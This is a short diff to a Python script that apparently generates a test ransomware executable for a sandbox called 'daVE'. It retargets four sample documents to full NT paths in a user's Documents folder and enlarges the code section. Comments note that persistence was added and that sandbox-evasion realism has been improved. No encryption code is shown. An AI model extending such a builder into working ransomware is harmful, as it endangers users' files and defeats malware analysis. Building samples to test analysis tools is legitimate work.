@@ -33,14 +33,18 @@ import struct, sys
 IMAGE_BASE = 0x140000000
 SEC_ALIGN, FILE_ALIGN = 0x1000, 0x200
 TEXT_RVA, TEXT_RAW_OFF, SIZE_HDRS = 0x1000, 0x400, 0x400
-TEXT_RAW_SIZE = 0xA00   # la persistencia agrego ~350 bytes de codigo y datos
+TEXT_RAW_SIZE = 0xE00   # la persistencia agrego ~350 bytes y las rutas de NT completas ~450 mas
 SIZE_IMAGE = 0x4000
 
 SYS_CREATE_FILE = 0x37   # se completa abajo desde la tabla real
 SYS = {}
 
-NAMES = [("doc0.txt", "doc0.txt.lock"), ("doc1.txt", "doc1.txt.lock"),
-         ("doc2.txt", "doc2.txt.lock"), ("doc3.txt", "doc3.txt.lock")]
+# LAS RUTAS SON DE NT, COMPLETAS · `\??\C:\...`.  Un cifrador de verdad baja por la carpeta del usuario y abre por ruta de NT; el nombre a pelo
+# (`doc0.txt`) que esta muestra usaba antes era un atajo que NT no acepta (OBJECT_PATH_SYNTAX_BAD) y que daVE toleraba, y esa tolerancia delataba la caja.
+# Los documentos viven donde vive un documento: `C:\Users\user\Documents`, que el arbol de Windows trae.
+DOCS = "\\??\\C:\\Users\\user\\Documents\\"
+NAMES = [(DOCS + "doc0.txt", DOCS + "doc0.txt.lock"), (DOCS + "doc1.txt", DOCS + "doc1.txt.lock"),
+         (DOCS + "doc2.txt", DOCS + "doc2.txt.lock"), (DOCS + "doc3.txt", DOCS + "doc3.txt.lock")]
 MSG   = b"daVE/ransom: 4 documentos cifrados y renombrados\n"
 MSG_NO = b"daVE/ransom: entorno sospechoso - no ejecuto el payload\n"
 
